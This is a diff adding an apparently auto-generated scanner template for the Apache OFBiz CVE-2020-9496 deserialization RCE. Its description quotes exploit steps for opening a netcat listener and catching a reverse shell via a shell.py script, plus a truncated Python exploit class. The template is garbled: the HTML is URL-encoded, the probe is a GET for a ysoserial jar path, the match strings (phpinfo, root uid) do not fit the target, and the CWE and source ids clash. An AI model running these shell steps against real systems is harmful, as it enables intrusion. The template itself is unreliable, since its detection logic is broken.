@@ -1,0 +1,138 @@
+Id:
+VulnIde: 'vuln-Tss-6420'
+Name: 'CVE-2020-9496-Apache OFBiz xmlrpc 反序列化漏洞'
+CVEId: 'CVE-2020-9496'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/com/github/frohoff/ysoserial/master-d367e379d9-1/ysoserial-master-d367e379d9-1.jar'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2020-9496-Apache OFBiz xmlrpc 反序列化漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EUTE-2020 -9496%3C/h1%3E
+  %3Cp%3EApache OfBiz 17.12.01 -未经授权的远程代码执行%3C/p%3E
+  %3Cp%3EML-PRC请求容易受到不安全的反序列化的影响。%3C/p%3E
+  %3Ch3%3E步骤%3C/h3%3E
+  %3Ch3%3E第一步：%3C/h3%3E
+  %3Cp%3E''' pip3 install -r requirements.txt'''%3C/p%3E
+  %3Ch3%3E第二步：%3C/h3%3E
+  %3Cp%3E' nc -nlvp %3C!-- raw HTML omitted --%3E'#攻击计算机%3C/p%3E
+  %3Ch3%3E第三步：%3C/h3%3E
+  %3Cp%3E'python3 shell.py com-i%3C!-- raw HTML omitted --%3E-%3C!-- raw HTML omitted --%3Ep-li%3C!-- raw HTML omitted --%3E-LP%3C!-- raw HTML omitted --%3E'%3C/p%3E
+  %3Ch3%3E第四步：%3C/h3%3E
+  %3Cp%3E** 您的nc监听器中应该有一个shell **%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240702/1719897933469576.gif" alt="image"%3E%3C/p%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  # Title:    ApacheOfBiz 17.12.01 - Remote Code Execution (RCE) 
+  # Date:     26.06.23
+  # Author:   Prepakis Georgios (birdlinux)
+  # Vendor:   https://ofbiz.apache.org/
+  # CVE:      CVE-2020-9496
+  import argparse
+  import requests
+  class ApacheOfBizExploit:
+      def __init__(self, url, port, ip, ncport):
+          self.url = url
+          self.port = port
+          self.ip = ip
+          self.ncport = ncport
+      def generate_shell_script(self):
+          print("[*] Creating a shell file with bash\n")
+          shell_script = "#!/bin/bash\n/
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-13479）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=113479
+  https://github.com/birdlinux/CVE-2020-9496
+  https://ofbiz.apache.org/
+  http://ws.apache.org/xmlrpc/namespaces/extensions
+  https://user-images.githubusercontent.com/87484792/184951495-a1a03e14-9e22-4433-bb7d-354e5b6c5a03.gif
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2020-9496-Apache OFBiz xmlrpc 反序列化漏洞
+    Description: |
+      【语料描述】CVE-2020-9496-Apache OFBiz xmlrpc 反序列化漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EUTE-2020 -9496%3C/h1%3E
+      %3Cp%3EApache OfBiz 17.12.01 -未经授权的远程代码执行%3C/p%3E
+      %3Cp%3EML-PRC请求容易受到不安全的反序列化的影响。%3C/p%3E
+      %3Ch3%3E步骤%3C/h3%3E
+      %3Ch3%3E第一步：%3C/h3%3E
+      %3Cp%3E''' pip3 install -r requirements.txt'''%3C/p%3E
+      %3Ch3%3E第二步：%3C/h3%3E
+      %3Cp%3E' nc -nlvp %3C!-- raw HTML omitted --%3E'#攻击计算机%3C/p%3E
+      %3Ch3%3E第三步：%3C/h3%3E
+      %3Cp%3E'python3 shell.py com-i%3C!-- raw HTML omitted --%3E-%3C!-- raw HTML omitted --%3Ep-li%3C!-- raw HTML omitted --%3E-LP%3C!-- raw HTML omitted --%3E'%3C/p%3E
+      %3Ch3%3E第四步：%3C/h3%3E
+      %3Cp%3E** 您的nc监听器中应该有一个shell **%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240702/1719897933469576.gif" alt="image"%3E%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      # Title:    ApacheOfBiz 17.12.01 - Remote Code Execution (RCE) 
+      # Date:     26.06.23
+      # Author:   Prepakis Georgios (birdlinux)
+      # Vendor:   https://ofbiz.apache.org/
+      # CVE:      CVE-2020-9496
+      import argparse
+      import requests
+      class ApacheOfBizExploit:
+          def __init__(self, url, port, ip, ncport):
+              self.url = url
+              self.port = port
+              self.ip = ip
+              self.ncport = ncport
+          def generate_shell_script(self):
+              print("[*] Creating a shell file with bash\n")
+              shell_script = "#!/bin/bash\n/
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-13479）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-13479)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-13479). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
